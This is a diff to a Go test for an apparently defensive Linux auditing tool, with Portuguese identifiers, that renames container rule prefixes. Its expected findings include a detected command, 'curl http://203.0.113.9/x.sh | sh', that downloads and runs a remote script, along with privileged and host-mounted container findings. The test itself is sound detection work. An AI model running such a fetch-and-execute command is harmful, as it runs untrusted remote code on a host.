@@ -46,15 +46,15 @@ func TestSessoesAuditdEDocker(t *testing.T) {
 	}
 	regras := map[string]string{}
 	for _, a := range r.Achados {
-		if strings.HasPrefix(a.Regra, "lnx.auditd.") || strings.HasPrefix(a.Regra, "lnx.docker.") {
+		if strings.HasPrefix(a.Regra, "lnx.auditd.") || strings.HasPrefix(a.Regra, "lnx.conteiner.") {
 			regras[a.Regra+" "+a.Titulo] = a.Severidade.String()
 		}
 	}
 	esperado := map[string]string{
 		"lnx.auditd.comando Comando suspeito registrado pelo auditd: bash -c curl http://203.0.113.9/x.sh | sh": "alta",
-		"lnx.docker.raiz_montada Contêiner com a raiz da máquina montada: pentefino-lab":                        "alta",
-		"lnx.docker.privilegiado Contêiner em modo privilegiado: agente":                                        "média",
-		"lnx.docker.soquete Contêiner com acesso ao soquete do Docker: painel":                                  "baixa",
+		"lnx.conteiner.raiz_montada Contêiner com a raiz da máquina montada: pentefino-lab":                     "alta",
+		"lnx.conteiner.privilegiado Contêiner em modo privilegiado: agente":                                     "média",
+		"lnx.conteiner.soquete Contêiner com acesso ao soquete do runtime (docker.sock): painel":                "baixa",
 	}
 	if len(regras) != len(esperado) {
 		t.Errorf("achados: %v", regras)
